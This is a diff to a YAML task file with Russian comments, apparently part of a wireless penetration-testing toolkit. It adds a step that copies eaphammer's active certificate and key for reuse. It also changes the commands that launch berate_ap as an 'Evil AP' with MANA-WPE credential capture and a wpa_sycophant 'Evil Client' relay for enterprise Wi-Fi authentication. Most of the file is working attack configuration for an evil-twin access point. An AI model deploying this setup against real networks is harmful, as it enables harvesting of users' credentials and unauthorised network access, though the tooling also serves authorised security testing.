@@ -1,4 +1,5 @@
-description: Relay. Пока не тестил
+description: |-
+  Relay. Пока не тестил. Берет себе тот же серт, что активен у eaphammer
 
 arguments:
   essid:
@@ -9,7 +10,7 @@ arguments:
     replacer: '#ap-wlan#'
   cl-wlan:
     description: имя интерфейса wlan для клиента
-    replacer: '#cl-wlan#' 
+    replacer: '#cl-wlan#'
 
 mode:
   format:
@@ -25,6 +26,18 @@ file_1:
 
 shell: bash
 item_1:
+  description: забрать текущий активный сертификат у eaphammer
+  script: |-
+    SRC_PEM="/etc/eaphammer/certs/active/fullchain.pem";
+    SRC_DH="/etc/eaphammer/certs/dh/dhparam.pem";
+    OUT_DIR="~/.config/etwincerts/berate_certs";
+    mkdir -p "$OUT_DIR";
+    openssl pkey -in "$SRC_PEM" -out "$OUT_DIR/hostapd.key.pem";
+    awk '/-----BEGIN CERTIFICATE-----/{c++} c==1{print}' "$SRC_PEM" > "$OUT_DIR/hostapd.cert.pem";
+    awk '/-----BEGIN CERTIFICATE-----/{c++} c>=2{print}' "$SRC_PEM" > "$OUT_DIR/hostapd.ca.pem";
+    cp "$SRC_DH" "$OUT_DIR/hostapd.dh.pem"
+
+item_2:
   description: запуск berate_ap (Evil AP)
   script: |-
     output='./mana-creds.txt';
@@ -34,9 +47,9 @@ item_1:
     sudo ip link set $apwlan down;
     sudo iw $apwlan set type managed; 
     sudo ip link set $apwlan up;
-    sudo berate_ap -n --eap --mana-wpe --wpa-sycophant --mana-credout $output $apwlan $ssid
+    sudo berate_ap -n --eap --eap-cert-path ~/.config/etwincerts/berate_certs --mana-wpe --wpa-sycophant --mana-credout $output $apwlan $ssid
 
-item_2:
+item_3:
   description: запуск wpa_sycophant (Evil Client)
   script: |-
     ssid=#essid#;
